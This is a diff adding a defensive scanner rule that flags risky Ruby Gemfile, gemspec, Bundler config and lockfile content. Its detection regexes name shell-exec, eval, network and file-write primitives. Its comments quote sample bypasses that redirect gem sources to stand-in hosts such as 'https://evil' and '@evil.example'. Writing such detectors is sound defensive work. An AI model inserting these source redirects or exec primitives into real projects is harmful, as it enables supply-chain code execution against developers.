@@ -16,6 +16,7 @@ import glob
 import itertools
 import functools
 import json
+import hashlib
 import os
 import posixpath
 import re
@@ -13256,6 +13257,7 @@ _FETCH_HUMAN_ESCAPABLE = (
     (patterns.LINT_CONFIG_PATH_RE, "a linter/test-runner config (.pylintrc/mypy.ini/pytest.ini/.rubocop.yml/.prettierrc/pyproject.toml)"),
     (patterns.PYB_PATH_RE, "a Python build-entry file (setup.py, pyproject.toml, setup.cfg, hatch_build.py, pdm_build.py)"),
     (patterns.HG_CONFIG_PATH_RE, "a Mercurial config file (.hg/hgrc, ~/.hgrc, Mercurial.ini, hgrc.d/*.rc)"),
+    (patterns.RUBY_EXEC_PATH_RE, "Ruby toolchain config (Gemfile, *.gemspec, .bundle/config, .rspec, .gemrc)"),
 )
 
 
@@ -32771,6 +32773,1207 @@ def rule_hg_config_exec_protect(ev: Event, policy=None) -> Optional[Decision]:
     return None
 
 
+# ---- Ruby / Bundler / RubyGems / RSpec exec config: human-escapable ----------
+_RBX_MAX_TEXT = 1024 * 1024
+_RBX_TOO_LARGE = ("<file>", "too large to inspect")
+
+# Ruby code primitives that run a program, evaluate a string as code, reach
+# the network, write files or mutate the process environment / load path.
+# Matched per line; the finding is (label, the whole stripped line), so a
+# line that already exists on disk never re-asks and an un-commented one does.
+_RBX_CODE_RES = (
+    ("shell backticks", re.compile(r"`(?!\s*git\s+ls-files(?:\s+-z)?\s*`)[^`\n]*`")),
+    ("%x() shell", re.compile(r"%x\s*[^\w\s]")),
+    ("process exec", re.compile(
+        r"(?<![\w.:])(?:system|exec|spawn|syscall|fork|exit!|abort)(?!:)\s*(?:\(|['\"%`\[]|\s+[^\s=:,)\]}.|&]|$)"
+        r"|\.(?:system|exec|spawn|fork|syscall)\b"
+        r"|\b(?:Process|Kernel|PTY|Open3)\s*(?:\.|::)\s*[\w`]")),
+    ("IO.popen", re.compile(
+        r"\bIO\s*(?:\.|::)\s*(?:popen(?!\s*\(\s*%w\s*[\[({<]\s*git\s+ls-files(?:\s+-z)?\s*[\])}>])"
+        r"|sysopen|write|binwrite|copy_stream|for_fd|new|open|read|readlines|readline"
+        r"|foreach|binread|pipe|select)\b"
+        # any `"|cmd"` string handed to a method: Ruby's IO read family and
+        # Kernel#open treat a leading `|` as a command (QA round 1)
+        r"|[(,]\s*['\"]\s*\||(?<![\w.])open\s*\(?\s*['\"]\s*\|"
+        r"|\b(?:read|readlines|foreach|binread|open|popen)\s+['\"]\s*\|")),
+    ("eval / dynamic dispatch", re.compile(
+        r"\b(?:eval|instance_eval|class_eval|module_eval|instance_exec|class_exec|module_exec"
+        r"|binding|send|__send__|public_send|const_get|const_set|define_method|method"
+        r"|instance_method|remove_method|alias_method|load|autoload|eval_gemfile)\b(?!:)\s*(?:\(|['\"%]|\s+\S|$)"
+        r"|\bRubyVM\b|\bObjectSpace\b|\bTracePoint\b|\bFiddle\b|\bMarshal\s*\.\s*load"
+        r"|\b(?:YAML|Psych)\s*\.\s*(?:unsafe_load|load)\b|\bERB\s*\.\s*new\b"
+        r"|\bat_exit\b|\bset_trace_func\b|\btrap\s*\(")),
+    ("network", re.compile(
+        r"\bNet\s*::\s*\w|\bURI\s*(?:\.\s*open|\s*\(\s*['\"]\w+:)|\bOpenURI\b|\bSocket\b"
+        r"|\bTCPSocket\b|\bUDPSocket\b|\bHTTParty\b|\bFaraday\b|\bOpenSSL\b|\bResolv\b")),
+    ("file write", re.compile(
+        r"\b(?:File|Dir|FileUtils|Pathname|Tempfile)\s*(?:\.|::)\s*"
+        r"(?:write|binwrite|open|new|delete|unlink|rename|symlink|link|chmod|chown"
+        r"|mkdir|mkdir_p|cp|cp_r|mv|rm|rm_rf|rm_f|ln|ln_s|ln_sf|install|touch|copy|move"
+        r"|mkfifo|truncate|utime|lchmod|lchown|tmpdir|mktmpdir|create)\b|\bFileUtils\b")),
+    ("environment write", re.compile(
+        r"\bENV\s*\[[^\]\n]*\]\s*(?:\|\||&&|\+|<<)?=(?!=|~)"
+        r"|\bENV\s*\.\s*(?:store|update|merge!|replace|delete|clear|shift|filter!|select!|reject!|keep_if|delete_if)\b"
+        r"|\$(?:LOAD_PATH|LOADED_FEATURES|PROGRAM_NAME|0|:|\")(?!\w)")),
+    ("RubyGems/Bundler hook", re.compile(
+        r"\bGem\s*\.\s*(?:pre|post|done)_\w+|\bGem\s*::\s*(?:Util|Ext|Installer|Uninstaller|"
+        r"Commands|CommandManager|Specification\s*\.\s*(?:load|add_spec|dirs))\b"
+        r"|\bBundler\s*(?:\.|::)\s*(?:Plugin|settings|with_\w*env|setup|require|ui|definition|"
+        r"rubygems|SharedHelpers|Source|Fetcher|Runtime|Installer|Env)\b")),
+)
+# `require "x"` / `require_relative "x"`: a non-literal argument, an
+# absolute / home / parent / cwd-relative path, or interpolation.
+_RBX_REQUIRE_RE = re.compile(
+    r"(?<![\w.:])(?P<kw>require|require_relative|gem_original_require)\b(?!:)\s*\(?\s*(?P<arg>[^\n)]{0,300})")
+# gem `require:` option -- Bundler.require (every Rails boot) passes it to
+# Kernel#require. Only false/true/nil or plain library names (string or array
+# of strings) pass (QA round 2: arrays and identifiers).
+_RBX_GEM_REQUIRE_OPT_RE = re.compile(r"(?:(?<![\w:])require[ \t]*:(?!:)|:require[ \t]*=>)[ \t]*(?P<v>[^\n]{0,400})")
+_RBX_REQ_NAME = r"""(?:"[\w+-][\w/+.-]{0,200}"|'[\w+-][\w/+.-]{0,200}')"""
+_RBX_REQ_OPT_OK_RE = re.compile(
+    r"^(?:false|true|nil|" + _RBX_REQ_NAME + r"|\[[ \t]*(?:" + _RBX_REQ_NAME + r"(?:[ \t]*,[ \t]*" + _RBX_REQ_NAME
+    + r")*[ \t]*,?)?[ \t]*\]|%w[\[(][ \t]*(?:[\w+-][\w/+.-]*[ \t]*)*[\])])(?=[ \t]*(?:,|\)|$|#|\bif\b|\bunless\b))")
+
+
+_RBX_REQ_PLATFORM_TERNARY_RE = re.compile(
+    r"^RUBY_PLATFORM[ \t]*=~[ \t]*/[\w|. \t-]{1,100}/i?[ \t]*\?[ \t]*(?P<a>" + _RBX_REQ_NAME
+    + r"|false|nil)[ \t]*:[ \t]*(?P<b>" + _RBX_REQ_NAME + r"|false|nil)(?=[ \t]*(?:,|\)|$|#))")
+
+
+def _rbx_require_opt_ok(v: str) -> bool:
+    v = (v or "").strip()
+    # `require: RUBY_PLATFORM =~ /darwin/i ? "rb-fsevent" : false` (Discourse,
+    # guard/listen setups): a platform test choosing between plain names
+    t_ = _RBX_REQ_PLATFORM_TERNARY_RE.match(v)
+    if t_:
+        return ".." not in t_.group(0) and "/." not in t_.group(0) and not re.search(
+            r"""["'][/~.]""", t_.group(0))
+    if re.match(r"""^(?:!{1,2}[ \t]*ENV[ \t]*\[[ \t]*["'][\w-]{1,80}["'][ \t]*\]"""
+                r"""|ENV[ \t]*\[[ \t]*["'][\w-]{1,80}["'][ \t]*\][ \t]*\.[ \t]*(?:nil|present|blank|empty)\?"""
+                r"""|ENV[ \t]*\.[ \t]*key\?[ \t]*\([ \t]*["'][\w-]{1,80}["'][ \t]*\))(?=[ \t]*(?:,|\)|$|#))""", v):
+        return True             # a boolean (`require: !!ENV["BULLET"]`) never names a file
+    m = _RBX_REQ_OPT_OK_RE.match(v)
+    if not m:
+        return False
+    return ".." not in m.group(0) and "/." not in m.group(0)
+
+
+_RBX_REQ_LITERAL_RE = re.compile(r"""^(['"])(?P<v>[\w./+-]{1,200})\1\s*(?:\)|;|$|\s+(?:if|unless)\b)""")
+_RBX_LOADPATH_OK_RE = re.compile(
+    r"""^\s*\$(?:LOAD_PATH|:)\s*\.\s*unshift\s*\(?\s*(?:lib|File\s*\.\s*expand_path\s*\(\s*['"](?:\.\./)?lib['"]\s*,\s*(?:__dir__|__FILE__)\s*\))\s*\)?"""
+    r"""(?:\s+unless\s+\$(?:LOAD_PATH|:)\s*\.\s*include\?\s*\(?\s*lib\s*\)?)?\s*$""")
+_RBX_LIB_ASSIGN_RE = re.compile(
+    r"""^\s*lib\s*=\s*File\s*\.\s*expand_path\s*\(\s*['"](?:\.\./)?lib['"]\s*,\s*(?:__dir__|__FILE__)\s*\)\s*$""", re.M)
+# Gemfile source redirects.
+_RBX_OFFICIAL_SRC_RE = re.compile(r"""^(?:(['"])https://(?:index\.)?rubygems\.org/?\1|:(?:rubygems|gemcutter|rubyforge))$""")
+# any `source` call, whatever follows it on the line (QA round 2:
+# `source("https://evil"); gem "x"` / `... if true`)
+_RBX_SOURCE_RE = re.compile(
+    r"""(?<![\w:@$])source\b(?![:?!=])[ \t]*(?:\([ \t\n]*)?(?P<v>"[^"\n]{0,300}"|'[^'\n]{0,300}'|:\w+|[^\s)]{0,300})""")
+_RBX_GEM_OPT_RE = re.compile(
+    # a keyword argument has no space before its colon (`source :rubygems`
+    # is a call with a symbol, not an option)
+    # Quoted / %s keys are the same option to Ruby and Bundler (QA round 3:
+    # `"path": "/x"`, `%s(path) => "/x"`, `"git" => ...`, `**{"git" => ..}`).
+    r"""(?:(?<![\w:"'])(?::?["'](?P<k3>git|github|gist|bitbucket|path|source|glob)["']"""
+    r"""|%s[(\[{<](?P<k4>git|github|gist|bitbucket|path|source|glob)[)\]}>])[ \t]*(?::(?!:)|=>)"""
+    r"|(?<![\w:])(?P<k>git|github|gist|bitbucket|path|source|git_source|glob):(?!:)"
+    r"|:(?P<k2>git|github|gist|bitbucket|path|source|glob)\s*=>)\s*(?P<v>[^,\n]{0,300})")
+# Structural option-key check (QA round 4: enumerating key spellings --
+# `%s|path|`, `"p\u0061th":`, `"#{"path"}":`, `%I[path][0] =>`,
+# `"path".to_sym =>` -- never ends). In a Gemfile every `=>` key must be a
+# plain symbol from the routine set, string-label keys (`"x":`) and `**`
+# splats always count.
+_RBX_SAFE_ARROW_KEYS = frozenset((
+    "require", "group", "groups", "platform", "platforms", "install_if",
+    "force_ruby_platform", "branch", "ref", "tag", "submodules", "development_group",
+    "name", "optional",
+))
+def _rbx_arrows(t: str):
+    """(pos, key text) for each `=>`: the text back to the previous `,`
+    `(` `[` `{` `|` or newline (at most 200 chars) -- linear, unlike a
+    lazy look-back regex tried at every offset."""
+    i = t.find("=>")
+    while i != -1:
+        lo = max(0, i - 200)
+        j = max(t.rfind(c, lo, i) for c in ",([{|\n")
+        s = j + 1 if j != -1 else lo
+        yield s, t[s:i]
+        i = t.find("=>", i + 2)
+# a string literal used as a `"key":` label (any content, incl. escapes and
+# nested interpolation): its closing quote directly followed by `:`
+_RBX_STR_LABEL_RE = re.compile(r"""["']:(?![:\w])""")
+_RBX_SPLAT_RE = re.compile(r"\*\*[ \t]*[\w{(\[:@$\"'%]|\bHash[ \t]*\[|\.to_h\b|\.to_sym\b|\.intern\b")
+# Every `gem` call must spell its arguments out literally (QA round 5: an
+# options Hash built in a variable -- `o[:path] = "/x"; gem "evil", o`,
+# `o.store(:git, ..)`, `gem(*a)` -- redirected the source unseen).
+_RBX_GEM_CALL_RE = re.compile(r"(?<![\w.:@$])gem\b(?![?!:=])[ \t]*(?P<paren>\()?")
+_RBX_LIT = r"""(?:"(?:[^"\\\n#]|\\.|#(?!\{))*"|'(?:[^'\\\n]|\\.)*'|%[wiWI]?[\[(][^\])\n]*[\])]|:\w+|\d[\w.]*|true|false|nil)"""
+_RBX_GEM_ARG_OK_RE = re.compile(
+    r"^(?:" + _RBX_LIT + r"|ENV[ \t]*(?:\.[ \t]*fetch[ \t]*\([ \t]*" + _RBX_LIT + r"(?:[ \t]*,[ \t]*" + _RBX_LIT
+    + r")?[ \t]*\)|\[[ \t]*" + _RBX_LIT + r"[ \t]*\])|\w+:(?!:)[^\n]*|:\w+[ \t]*=>[^\n]*|['\"][^'\"\n]*['\"][ \t]*=>[^\n]*)"
+    r"(?:[ \t]+(?:if|unless|end)\b[^\n]*|[ \t]*\}[^\n]*)?$")
+_RBX_GEM_NAME_OK_RE = re.compile(
+    r"^(?:" + _RBX_LIT + r")(?:[ \t]+(?:if|unless|do|end)\b[^\n]*|[ \t]*[{}][^\n]*)?$")
+
+
+def _rbx_split_args(s: str) -> list:
+    """Top-level comma split (quotes / brackets respected); stops at the
+    call's closing paren or end of the (continued) statement."""
+    out, cur, depth, q, i = [], [], 0, None, 0
+    while i < len(s):
+        c = s[i]
+        if q:
+            cur.append(c)
+            if c == "\\" and i + 1 < len(s):
+                cur.append(s[i + 1])
+                i += 2
+                continue
+            if c == q:
+                q = None
+            i += 1
+            continue
+        if c in "\"'":
+            q = c
+        elif c in "([{":
+            depth += 1
+        elif c in ")]}":
+            if depth == 0:
+                break
+            depth -= 1
+        elif c == "\n" and depth == 0:
+            if not "".join(cur).rstrip().endswith(",") and "".join(cur).strip():
+                break
+        elif c == "," and depth == 0:
+            out.append("".join(cur))
+            cur = []
+            i += 1
+            if len(out) > 24:
+                return out + ["<too many arguments>"]   # bounded; judged non-literal
+            continue
+        elif c == ";" and depth == 0:
+            break
+        elif c == "#" and depth == 0 and not (i + 1 < len(s) and s[i + 1] == "{"):
+            break
+        cur.append(c)
+        i += 1
+    if "".join(cur).strip():
+        out.append("".join(cur))
+    return [_RBX_WS_RE.sub(" ", a).strip() for a in out]
+
+
+_RBX_WS_RE = re.compile(r"\s+")
+
+
+def _rbx_const_safe(t: str, name: str, memo: dict) -> bool:
+    """A constant assigned exactly once to a string literal (or ENV.fetch of
+    literals) and never indexed / method-called -- e.g. sidekiq's
+    `RAILS_VERSION = "~> 7.1"` used as `gem "actionpack", RAILS_VERSION`.
+    Judged lazily for constants actually passed to gem(), at most 32."""
+    if name in memo:
+        return memo[name]
+    if len(memo) >= 32 or not re.fullmatch(r"[A-Z][A-Z0-9_]{0,60}", name):
+        return False
+    memo[name] = False
+    assigns = list(re.finditer(r"^[ \t]*" + name + r"[ \t]*=(?!=)[ \t]*(?P<v>[^\n]{0,300})$", t, re.M))
+    if len(assigns) != 1:
+        return False
+    for m in assigns:
+        v = m.group("v").strip()
+        if not re.fullmatch(r"(?:" + _RBX_LIT + r"|ENV[ \t]*\.[ \t]*fetch[ \t]*\([ \t]*" + _RBX_LIT
+                            + r"(?:[ \t]*,[ \t]*" + _RBX_LIT + r")?[ \t]*\))[ \t]*(?:\.freeze)?", v):
+            return False
+    if len(re.findall(r"(?<![\w:])" + name + r"[ \t]*(?:\|\||&&|\+|-|\*)?=(?!=)", t)) != 1:
+        return False
+    if re.search(r"(?<![\w:])" + name + r"[ \t]*(?:\[|\.(?!freeze\b)|<<)|const_set|remove_const", t):
+        return False
+    memo[name] = True
+    return True
+
+
+def _rbx_gem_call_findings(t: str) -> list:
+    out = []
+    memo = {}
+    for n_, m in enumerate(_RBX_GEM_CALL_RE.finditer(t)):
+        if n_ >= 512:
+            out.append(("gem call", f"<overflow:{len(t)}>"))
+            break
+        rest = t[m.end():m.end() + 600]
+        if not m.group("paren"):
+            if not rest[:1].strip() and rest.strip()[:1] in ("", "\n"):
+                continue
+        args = _rbx_split_args(rest)
+        if not args:
+            continue
+        if not _RBX_GEM_NAME_OK_RE.match(args[0]) or any(
+                not (_RBX_GEM_ARG_OK_RE.match(a)
+                     or _rbx_const_safe(t, re.sub(r"[ \t]+(?:if|unless)\b.*", "", a), memo))
+                for a in args[1:]):
+            out.append(("non-literal gem() argument (options built elsewhere)", _rbx_line(t, m.start())))
+    return out
+
+
+# Token-only match (QA round 7): the keyword anywhere as an identifier --
+# not after a word char / `@` `$` / a quote, not a `:sym` (but `self::path`
+# counts), not a `key:` label, not a local-variable assignment. Nothing after
+# it is consumed, so a nested `install_if ... do path(..)` is seen too, and
+# `path"E"`, `path\<newline>(..)`, `1-path(..)`, `1/path(..)` all match.
+_RBX_BLOCK_SRC_RE = re.compile(
+    r"""(?<![\w@$"'])(?<![^:]:)(?<!^:)(?P<k>git|github|gist|bitbucket|path|git_source|plugin|install_if|gemspec)\b"""
+    r"""(?![?!]|:(?!:)|[ \t]*=(?![=~>]))""", re.M)
+_RBX_GIT_SOURCE_OK_RE = re.compile(
+    r"""^\(?\s*:github\s*\)?\s*(?:\{|do)\s*\|\s*(\w+)\s*\|\s*(?:(?:\1\s*=\s*"#\{\1\}/#\{\1\}"\s+unless\s+\1\s*\.\s*include\?\s*\(\s*["']/["']\s*\)\s*;?\s*)?)"https://github\.com/#\{\1\}(?:\.git)?"\s*(?:\}|end)?\s*$""")
+
+
+_RBX_FULL_COMMENT_RE = re.compile(r"^[ \t]*#(?!\{)[^\n]*$", re.M)
+_RBX_GEM_TRAIL_COMMENT_RE = re.compile(
+    # unambiguous (each element parses one way) -- QA round 5: the old
+    # `[\w:]+ (?::|=>)? [\w:]+?` element split a word many ways and went
+    # exponential across comma-separated elements with no `#`
+    r"""^(?P<code>[ \t]*gem[ \t]+(?:"[^"\\#\n]*"|'[^'\\#\n]*')"""
+    r"""(?:[ \t]*,[ \t]*(?:"[^"\\#\n]*"|'[^'\\#\n]*'"""
+    r"""|(?::\w+|\w+:(?!:)|\w+(?=[ \t]*=>))[ \t]*(?:=>[ \t]*)?(?:"[^"\\#\n]*"|'[^'\\#\n]*'|:\w+|\w+(?![\w:])|%[iw]\[[\w \t]*\])"""
+    r"""|:\w+(?![\w:])|\w+(?![\w:])))*[ \t]*)#[^\n]*$""",
+    re.M)
+
+
+_RBX_LINE_CACHE = {}
+
+
+def _rbx_line(text: str, pos: int) -> str:
+    """The (whitespace-collapsed) line holding ``pos``; bounded so a huge
+    single-line file stays linear (a long line is keyed by a window)."""
+    # window aligned to fixed 4 KB blocks, so every match on one long line
+    # shares a cached snippet (perf, QA round 5)
+    blk = (pos // 4096) * 4096
+    lo = max(0, blk - 4096)
+    s = text.rfind("\n", lo, pos)
+    s = s + 1 if s != -1 else lo
+    hi = min(len(text), blk + 8192)
+    e = text.find("\n", pos, hi)
+    if e == -1:
+        e = hi
+    key = (id(text), len(text), s, e)
+    hit = _RBX_LINE_CACHE.get(key)
+    if hit is not None:
+        return hit
+    if len(_RBX_LINE_CACHE) > 8192:
+        _RBX_LINE_CACHE.clear()
+    res = _rbx_line_impl(text, s, e)
+    _RBX_LINE_CACHE[key] = res
+    return res
+
+
+def _rbx_line_impl(text: str, s: int, e: int) -> str:
+    ln = re.sub(r"\s+", " ", text[s:e].strip())
+    if len(ln) <= 300:
+        return ln
+    # long line: keep the identity of ALL of it, so a change past column 300
+    # of an existing flagged line still counts as new
+    return ln[:280] + "…#" + hashlib.sha1(ln.encode("utf-8", "replace")).hexdigest()[:12]
+
+
+# Gemfiles/gemspecs are a few KB; a larger one is not inspected line by line
+# (keeps the regex pass well under the hook budget -- QA round 1).
+_RBX_MAX_RUBY = 256 * 1024
+
+
+def _rbx_ruby_findings(text, kind: str = "gemfile", fragment: bool = False) -> list:
+    """(label, line) for each exec primitive / source redirect in Ruby text
+    (a Gemfile / gems.rb / *.gemfile / *.gemspec)."""
+    if not isinstance(text, str) or not text:
+        return []
+    if len(text) > _RBX_MAX_RUBY:
+        return [_RBX_TOO_LARGE]
+    out = []
+    _RBX_LINE_CACHE.clear()      # keyed by id(): valid only while `t` is alive
+    t = text.replace("\r\n", "\n").replace("\r", "\n")
+    # Full-line comments are not code (QA round 1: prose like "send
+    # exceptions to Sentry" asked); un-commenting one later is a new line,
+    # so it still asks. A trailing comment is dropped only after a plain
+    # `gem "name"...` call whose prefix holds no %-literal, regex or heredoc.
+    t = _RBX_FULL_COMMENT_RE.sub("", t)
+    t = _RBX_GEM_TRAIL_COMMENT_RE.sub(r"\g<code>", t)
+    has_lib_assign = bool(_RBX_LIB_ASSIGN_RE.search(t))
+    for label, rx in _RBX_CODE_RES:
+        for n_, m in enumerate(rx.finditer(t)):
+            if n_ >= 512:
+                out.append((label, f"<overflow:{len(t)}>"))
+                break
+            # a word inside a gem-name / require string (`"posix-spawn"`,
+            # `"dotenv/load"`) is data; `-system(..)` / `1/system(..)` are
+            # operators applied to a real call and still count (QA round 2)
+            if label in ("process exec", "eval / dynamic dispatch") and m.start() >= 2 \
+                    and t[m.start() - 1] in "/-" and (t[m.start() - 2].isalnum() or t[m.start() - 2] == "_"):
+                w_ = re.match(r"[\w!]+", t[m.start():])
+                nxt = t[m.start() + len(w_.group(0)):m.start() + len(w_.group(0)) + 1] if w_ else ""
+                if nxt in ("'", '"'):
+                    continue
+            line = _rbx_line(t, m.start())
+            if label == "environment write" and "$" in m.group(0) and kind == "gemspec" and (
+                    (_RBX_LOADPATH_OK_RE.match(line) and (has_lib_assign or "expand_path" in line)
+                     and not fragment)
+                    or re.fullmatch(r"(?:\w+\s*=\s*)?\$(?:LOAD_PATH|:)\s*\.\s*include\?\s*\(?\s*lib\s*\)?", line)):
+                continue
+            out.append((label, line))
+    for n_, m in enumerate(_RBX_GEM_REQUIRE_OPT_RE.finditer(t)):
+        if n_ >= 512:
+            out.append(("gem require:", f"<overflow:{len(t)}>"))
+            break
+        if not _rbx_require_opt_ok(m.group("v")):
+            out.append(("gem require: option naming a path / computed value", _rbx_line(t, m.start())))
+    for n_, m in enumerate(_RBX_REQUIRE_RE.finditer(t)):
+        if n_ >= 512:
+            out.append(("require", f"<overflow:{len(t)}>"))
+            break
+        arg = m.group("arg").strip()
+        lm = _RBX_REQ_LITERAL_RE.match(arg)
+        if re.match(r"""^File\s*\.\s*(?:expand_path|join)\s*\(\s*['"](?:\.\./)?lib/[\w/+-]+['"]\s*,\s*(?:__FILE__|__dir__)\s*\)\s*\)?\s*$""", arg):
+            continue
+        if lm:
+            v = lm.group("v")
+            if m.group("kw") == "require":
+                if not (v.startswith(("/", ".", "~")) or ".." in v or "\\" in v):
+                    continue
+            else:
+                # require_relative of a file inside the gem's own lib/
+                if re.fullmatch(r"(?:\./)?lib/[\w/+-]{1,200}(?:\.rb)?", v) and ".." not in v:
+                    continue
+        out.append(("require of a path / computed name", _rbx_line(t, m.start())))
+    if kind != "gemspec":
+        for n_, m in enumerate(_RBX_SOURCE_RE.finditer(t)):
+            if n_ >= 512:
+                out.append(("gem source", f"<overflow:{len(t)}>"))
+                break
+            v = m.group("v").strip()
+            rest_ = t[m.end():m.end() + 400].split("\n", 1)[0]   # bounded (perf)
+            # the official literal must END the argument (QA round 3:
+            # `"https://rubygems.org" + "@evil.example"` -> host evil.example)
+            if _RBX_OFFICIAL_SRC_RE.match(v) and re.match(
+                    r"[ \t]*(?:\)[ \t]*)?(?:do\b|\{|;|if\b|unless\b|#|$)", rest_):
+                # ... and no leading-dot continuation on the next code line
+                # reopens the literal as a receiver (QA round 4:
+                # `source "https://rubygems.org"\n  .sub("rubygems.org", "evil")`)
+                nl_ = t.find("\n", m.end(), m.end() + 400)
+                nxt = t[nl_ + 1:nl_ + 1 + 2000].lstrip(" \t\n") if nl_ != -1 else ""
+                if not re.match(r"&?\.", nxt):
+                    continue
+            out.append(("gem source", _rbx_line(t, m.start())))
+        for n_, m in enumerate(_RBX_GEM_OPT_RE.finditer(t)):
+            if n_ >= 512:
+                out.append(("gem option source", f"<overflow:{len(t)}>"))
+                break
+            k = (m.group("k") or m.group("k2") or m.group("k3") or m.group("k4") or "").lower()
+            v = m.group("v").strip()
+            if k == "source" and _RBX_OFFICIAL_SRC_RE.match(v.rstrip(") ")):
+                continue
+            ln_ = _rbx_line(t, m.start())
+            if k == "path" and re.fullmatch(
+                    r"""gemspec\s*\(?\s*(?:name:\s*['"][\w.-]+['"]\s*,\s*)?path:\s*['"]\.{1,2}/?['"]\s*\)?""", ln_):
+                continue               # Appraisal's `gemspec path: "../"`: the gemspec is judged itself
+            out.append((f"gem {k}: source", ln_))
+        out.extend(_rbx_gem_call_findings(t))
+        for n_, (apos, k) in enumerate(_rbx_arrows(t)):
+            if n_ >= 512:
+                out.append(("gem option key", f"<overflow:{len(t)}>"))
+                break
+            k = k.strip()
+            if re.fullmatch(r"(?:rescue\b.*|:(\w+))", k) and (
+                    k.startswith("rescue") or k[1:] in _RBX_SAFE_ARROW_KEYS):
+                continue
+            if re.fullmatch(r":(?:git|github|gist|bitbucket|path|source|glob)", k):
+                continue           # reported by the option loop above
+            out.append(("non-literal / unusual option key", _rbx_line(t, apos)))
+        for rx_, lab_ in ((_RBX_STR_LABEL_RE, "string-label option key"),
+                          (_RBX_SPLAT_RE, "computed options (splat / Hash[] / to_sym)")):
+            for n_, m in enumerate(rx_.finditer(t)):
+                if n_ >= 512:
+                    out.append((lab_, f"<overflow:{len(t)}>"))
+                    break
+                out.append((lab_, _rbx_line(t, m.start())))
+        # the standard `git_source(:github) { |repo| "https://github.com/..." }`
+        # idiom (judged as a whole below) is blanked so its URL's words
+        # aren't read as directives
+        tb = t
+        for gm in re.finditer(r"(?<![\w.:@$])git_source\b[^\n]{0,300}", t):
+            v_ = gm.group(0)[len("git_source"):].strip()
+            if _RBX_GIT_SOURCE_OK_RE.match(v_):
+                tb = tb[:gm.start() + 10] + " " * (gm.end() - gm.start() - 10) + tb[gm.end():]
+        for n_, m in enumerate(_RBX_BLOCK_SRC_RE.finditer(tb)):
+            if n_ >= 512:
+                out.append(("source block", f"<overflow:{len(t)}>"))
+                break
+            k = m.group("k").lower()
+            st = m.start()
+            pre = t[max(0, st - 40):st]
+            nxt = t[m.end():m.end() + 1]
+            # data: the word inside a gem-name / path string (`"rubocop-git"`,
+            # `"lib/path"`, `"foo.gemspec"`) -- but `self.path"E"` is a call
+            # after `.`/`-`/`/`: a call (`d.path(..)` with `d = self`,
+            # `1-path(..)`) when a call-start follows; otherwise data
+            # (`github.com`, a word in a path string)
+            if re.search(r"[-/.]$", pre):
+                # `1-path(..)` / `1/path (..)` are calls; `https://github.com`
+                # and a word after `-`/`/` followed by anything else is data
+                if nxt in ("'", '"') and re.search(r"\w[-/]$", pre):
+                    continue
+                if nxt not in ("(", " ", "\t", "\\", "{", "'", '"', ":", "%", "["):
+                    continue
+            v = t[m.end():m.end() + 300].split("\n", 1)[0].strip()
+            if k == "git_source" and not tb[m.end():m.end() + 300].split("\n", 1)[0].strip():
+                continue               # blanked standard idiom
+            if v.startswith("("):
+                v = v[1:].strip()
+            if k == "gemspec":
+                # `gemspec` / `gemspec path: "."`-less forms load the local
+                # gemspec (judged itself); a path / name elsewhere is not
+                if not v or re.fullmatch(r"(?:#.*)?", v):
+                    continue
+                if re.fullmatch(r"(?:(?:name|path):\s*['\"](?:[\w.-]+|\.\.?/?)['\"]\s*,?\s*)*(?:development_group:\s*:\w+)?\s*(?:#.*)?", v):
+                    continue
+            if k == "git_source" and _RBX_GIT_SOURCE_OK_RE.match(v):
+                continue
+            if k == "install_if":
+                continue               # its body is scanned like everything else
+            out.append((f"{k} directive", _rbx_line(t, m.start())))
+    else:
+        for n_, m in enumerate(re.finditer(r"\.\s*extensions\s*(?:=|<<|\.\s*(?:push|concat|unshift))", t)):
+            if n_ >= 512:
+                break
+            out.append(("native extension build script", _rbx_line(t, m.start())))
+    return out
+
+
+def _rbx_lock_findings(text, kind: str = "lock", fragment: bool = False) -> list:
+    if not isinstance(text, str) or not text:
+        return []
+    if len(text) > _RBX_MAX_TEXT:
+        return [_RBX_TOO_LARGE]
+    out = []
+    for line in text.replace("\r", "\n").split("\n"):
+        m = re.match(r"^\s*remote:\s*(.*?)\s*$", line)
+        if not m:
+            continue
+        v = m.group(1)
+        if re.fullmatch(r"https://(?:index\.)?rubygems\.org/?|\.", v):
+            continue
+        out.append(("lockfile remote", line.strip()[:300]))
+    return out
+
+
+_RBX_BUNDLE_BENIGN = frozenset((
+    "JOBS", "RETRY", "TIMEOUT", "WITHOUT", "WITH", "ONLY", "DEPLOYMENT", "FROZEN",
+    "CLEAN", "NO_PRUNE", "CACHE_ALL", "CACHE_ALL_PLATFORMS", "DISABLE_SHARED_GEMS",
+    "SILENCE_ROOT_WARNING", "SILENCE_DEPRECATIONS", "PATH__SYSTEM",
+    "DEFAULT_INSTALL_USES_PATH", "AUTO_INSTALL", "FORCE_RUBY_PLATFORM",
+    "SPECIFIC_PLATFORM", "IGNORE_MESSAGES", "ALLOW_OFFLINE_INSTALL", "PREFER_PATCH",
+    "DISABLE_VERSION_CHECK", "NO_INSTALL", "GLOBAL_GEM_CACHE", "LOCKFILE_CHECKSUMS",
+    "SUPPRESS_INSTALL_USING_MESSAGES", "UPDATE_REQUIRES_ALL_FLAG", "INIT_GEMS_RB",
+    "DISABLE_EXEC_LOAD", "PATH_RELATIVE_TO_CWD", "IGNORE_FUNDING_REQUESTS",
+    "GLOBAL_PATH_APPENDS_RUBY_SCOPE", "DISABLE_PLATFORM_WARNINGS", "CACHE_ALL_PLATFORMS",
+))
+# Benign only when the value is a plain relative directory.
+_RBX_BUNDLE_DIR_KEYS = frozenset(("PATH", "BIN", "CACHE_PATH"))
+_RBX_BUNDLE_DANGER_PREFIX = ("MIRROR__", "BUILD__", "LOCAL__", "GEMFILE", "APP_CONFIG",
+                             "SSL_", "SHEBANG", "PLUGINS", "LOCKFILE", "CONSOLE",
+                             "USER_HOME", "TMPDIR", "SYSTEM_BINDIR")
+
+
+def _rbx_bundle_key_unsafe(key: str, val: str) -> bool:
+    k = key.strip().strip("'\"").upper()
+    if k.startswith("BUNDLE_"):
+        k = k[7:]
+    k = k.replace("-", "_").replace(".", "__")
+    v = (val or "").strip().strip("'\"").strip()
+    if k.startswith("GEM__"):
+        return False                   # `bundle gem` scaffolding defaults (test/ci/mit/coc)
+    if k in _RBX_BUNDLE_BENIGN:
+        return False
+    if k in _RBX_BUNDLE_DIR_KEYS:
+        return not (v and not v.startswith(("/", "~", "$", "%")) and ".." not in v
+                    and not re.match(r"^[A-Za-z]:", v) and "\\\\" not in v)
+    if k.startswith(_RBX_BUNDLE_DANGER_PREFIX):
+        return True
+    if "__" in k:
+        return False                   # host credentials: BUNDLE_GEMS__EXAMPLE__COM
+    return True
+
+
